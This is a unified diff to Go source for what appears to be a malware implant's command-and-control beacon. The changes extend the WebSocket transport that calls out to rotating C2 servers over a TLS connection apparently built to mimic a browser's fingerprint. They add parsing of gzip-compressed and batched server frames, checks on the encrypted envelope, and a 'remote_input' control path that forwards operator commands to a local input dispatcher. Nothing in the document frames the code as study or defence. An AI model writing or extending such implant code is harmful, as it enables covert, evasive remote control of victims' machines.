@@ -4,7 +4,12 @@
 package main
 
 import (
+	"bytes"
+	"compress/gzip"
+	"encoding/json"
 	"fmt"
+	"io"
+	"net"
 	"net/http"
 	"net/url"
 	"strings"
@@ -22,6 +27,15 @@ var (
 	// concurrent callers cannot interleave frames on the shared connection.
 	wssRoundTripMu sync.Mutex
 )
+
+// The server may gzip a frame and wrap several messages in {"messages":[...]}.
+// Allow bounded envelope overhead on the compressed wire frame; the decoded
+// beacon payload itself remains capped at maxBeaconResponseBytes.
+const maxWSBeaconFrameBytes = maxBeaconResponseBytes + 64*1024
+
+type wsBatchEnvelope struct {
+	Messages []json.RawMessage `json:"messages"`
+}
 
 func sendWSSBeacon(body []byte) []byte {
 	startIdx := int(currentC2Idx.Load())
@@ -74,8 +88,6 @@ func wssRoundTrip(wsURL string, body []byte) ([]byte, error) {
 	if err != nil {
 		return nil, err
 	}
-	// Deadline failures only mean the connection is already unusable; the
-	// next write/read surfaces it.
 	_ = conn.SetWriteDeadline(time.Now().Add(15 * time.Second))
 	// Binary frames: body-length jitter can append non-UTF-8 bytes.
 	if err := conn.WriteMessage(websocket.BinaryMessage, body); err != nil {
@@ -83,12 +95,145 @@ func wssRoundTrip(wsURL string, body []byte) ([]byte, error) {
 		return nil, err
 	}
 	_ = conn.SetReadDeadline(time.Now().Add(30 * time.Second))
-	_, resp, err := conn.ReadMessage()
-	if err != nil {
-		wssInvalidate()
+	conn.SetReadLimit(maxWSBeaconFrameBytes)
+	for {
+		_, frame, err := conn.ReadMessage()
+		if err != nil {
+			wssInvalidate()
+			return nil, err
+		}
+		messages, err := decodeWSSBeaconFrame(frame, maxBeaconResponseBytes)
+		if err != nil {
+			wssInvalidate()
+			return nil, err
+		}
+		var response []byte
+		for _, message := range messages {
+			handleWSSControl(message)
+			if response == nil && isWSSBeaconResponse(message) {
+				response = message
+			}
+		}
+		if response != nil {
+			return response, nil
+		}
+	}
+}
+
+// decodeWSSBeaconFrame accepts the three server wire shapes: a plain JSON
+// envelope, a gzip-compressed envelope/batch, and an uncompressed batch. The
+// output limit is applied after inflation so a gzip bomb cannot allocate an
+// arbitrary buffer.
+func decodeWSSBeaconFrame(frame []byte, limit int) ([][]byte, error) {
+	if limit <= 0 || len(frame) == 0 || len(frame) > limit+64*1024 {
+		return nil, fmt.Errorf("invalid WebSocket beacon frame size %d", len(frame))
+	}
+	data := frame
+	if len(data) >= 2 && data[0] == 0x1f && data[1] == 0x8b {
+		zr, err := gzip.NewReader(bytes.NewReader(data))
+		if err != nil {
+			return nil, fmt.Errorf("WebSocket gzip header: %w", err)
+		}
+		out, readErr := io.ReadAll(io.LimitReader(zr, int64(limit)+1))
+		closeErr := zr.Close()
+		if readErr != nil {
+			return nil, fmt.Errorf("WebSocket gzip body: %w", readErr)
+		}
+		if closeErr != nil {
+			return nil, fmt.Errorf("WebSocket gzip close: %w", closeErr)
+		}
+		if len(out) > limit {
+			return nil, fmt.Errorf("WebSocket beacon frame expands beyond %d bytes", limit)
+		}
+		data = out
+	}
+	if !isWSSJSONObject(data) {
+		return nil, fmt.Errorf("WebSocket beacon frame is not a JSON object")
+	}
+	var probe struct {
+		Messages json.RawMessage `json:"messages"`
+	}
+	if err := json.Unmarshal(data, &probe); err != nil {
 		return nil, err
 	}
-	return resp, nil
+	if len(probe.Messages) == 0 {
+		if len(data) > limit {
+			return nil, fmt.Errorf("WebSocket beacon frame exceeds %d bytes", limit)
+		}
+		return [][]byte{data}, nil
+	}
+	if string(probe.Messages) == "null" {
+		return nil, fmt.Errorf("WebSocket beacon batch is null")
+	}
+	var batch wsBatchEnvelope
+	if err := json.Unmarshal(data, &batch); err != nil {
+		return nil, fmt.Errorf("WebSocket beacon batch: %w", err)
+	}
+	if len(batch.Messages) == 0 {
+		return nil, fmt.Errorf("WebSocket beacon batch is empty")
+	}
+	messages := make([][]byte, len(batch.Messages))
+	for i, raw := range batch.Messages {
+		if !isWSSJSONObject(raw) {
+			return nil, fmt.Errorf("WebSocket batch message %d is invalid", i)
+		}
+		messages[i] = raw
+	}
+	return messages, nil
+}
+
+func isWSSJSONObject(raw []byte) bool {
+	trimmed := bytes.TrimSpace(raw)
+	return len(trimmed) >= 2 && trimmed[0] == '{' && json.Valid(trimmed)
+}
+
+func isWSSBeaconResponse(raw []byte) bool {
+	var env struct {
+		CipherB64 string `json:"c"`
+		Seq       uint64 `json:"seq"`
+		ECDHPub   string `json:"ecdh_pub"`
+		MAC       string `json:"mac"`
+		LastSeq   uint64 `json:"last_seq"`
+	}
+	if json.Unmarshal(raw, &env) != nil {
+		return false
+	}
+	return env.CipherB64 != "" || env.ECDHPub != "" || env.MAC != "" || env.LastSeq > 0
+}
+
+// handleWSSControl consumes out-of-band controls that share the beacon socket.
+// They are never returned to the beacon parser as if they were an envelope.
+func handleWSSControl(raw []byte) {
+	var control struct {
+		Type      string          `json:"type"`
+		InputType string          `json:"input_type"`
+		Data      json.RawMessage `json:"data"`
+	}
+	if json.Unmarshal(raw, &control) != nil || control.Type != "remote_input" {
+		return
+	}
+	if control.InputType == "" || len(control.Data) == 0 || len(control.Data) > 64*1024 {
+		if Debug {
+			fmt.Println("[!] WS remote_input control is malformed")
+		}
+		return
+	}
+	var event map[string]json.RawMessage
+	if err := json.Unmarshal(control.Data, &event); err != nil || event == nil {
+		if Debug {
+			fmt.Println("[!] WS remote_input data is malformed")
+		}
+		return
+	}
+	eventType, _ := json.Marshal(control.InputType)
+	event["type"] = eventType
+	payload, err := json.Marshal(event)
+	if err != nil {
+		return
+	}
+	if _, err := remoteInputDispatch(string(payload)); err != nil && Debug {
+		fmt.Printf("[!] WS remote_input failed: %v\n", err)
+	}
 }
 
 func wssDial(wsURL string) (*websocket.Conn, error) {
@@ -120,8 +265,9 @@ func wssDial(wsURL string) (*websocket.Conn, error) {
 		header.Set(k, v)
 	}
 	dialer := &websocket.Dialer{
-		HandshakeTimeout: 10 * time.Second,
-		NetDialContext:   utlsDialContext,
+		HandshakeTimeout:  10 * time.Second,
+		NetDialContext:    (&net.Dialer{Timeout: 15 * time.Second}).DialContext,
+		NetDialTLSContext: utlsDialContext,
 	}
 	conn, resp, err := dialer.Dial(wsURL, header)
 	if err != nil {
